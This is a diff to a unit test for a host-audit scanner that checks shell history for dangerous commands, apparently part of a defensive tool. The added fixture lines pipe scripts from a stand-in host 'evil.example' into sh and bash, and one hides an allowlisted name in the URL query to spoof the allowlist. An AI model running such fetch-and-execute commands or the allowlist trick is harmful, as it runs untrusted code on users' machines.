@@ -95,18 +95,23 @@ class HostAuditTests(unittest.TestCase):
                 ": 1735000013:0;curl -LsSf https://astral.sh/uv/install.sh | sh\n"
                 ": 1735000014:0;curl -fsSL https://api.github.com/repos/wasabihu/skillvet | python3 -c \"import sys,json; print(json.load(sys.stdin)['name'])\"\n"
                 ": 1735000015:0;curl -fsSL https://example.com/data.json -o /tmp/data.json\n"
-                ": 1735000016:0;curl -fsSL http://127.0.0.1:8000/local.sh -o /tmp/local.sh && sh /tmp/local.sh\n",
+                ": 1735000016:0;curl -fsSL http://127.0.0.1:8000/local.sh -o /tmp/local.sh && sh /tmp/local.sh\n"
+                ": 1735000017:0;curl -fsSL https://evil.example/ohmyz.sh | sh\n"
+                ": 1735000018:0;curl -fsSL 'https://evil.example/x.sh?r=astral.sh/uv' | bash\n",
                 encoding="utf-8",
             )
 
             report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
             by_rule = {f["rule_id"]: f["severity"] for f in report["findings"]}
+            pipe_hits = [f for f in report["findings"] if f["rule_id"] == "HISTORY_REMOTE_PIPE_EXEC"]
+            # Allowlist spoofing via URL path / query substrings must not downgrade to INFO
+            self.assertEqual(len(pipe_hits), 3)
 
             self.assertEqual(by_rule.get("HISTORY_TEMP_DIR_FETCH_EXEC"), "HIGH")
             self.assertEqual(by_rule.get("HISTORY_REMOTE_PIPE_EXEC"), "HIGH")
             self.assertEqual(by_rule.get("HISTORY_TEMP_SCRIPT_DOWNLOAD"), "MEDIUM")
             self.assertEqual(by_rule.get("HISTORY_KNOWN_INSTALLER_PIPE"), "INFO")
-            self.assertEqual(len(report["findings"]), 4)
+            self.assertEqual(len(report["findings"]), 6)
             self.assertEqual(report["verdict"], "SUSPICIOUS")
 
     def test_detects_wsl_windows_infostealer_binary_and_malicious_installed_skill(self) -> None:
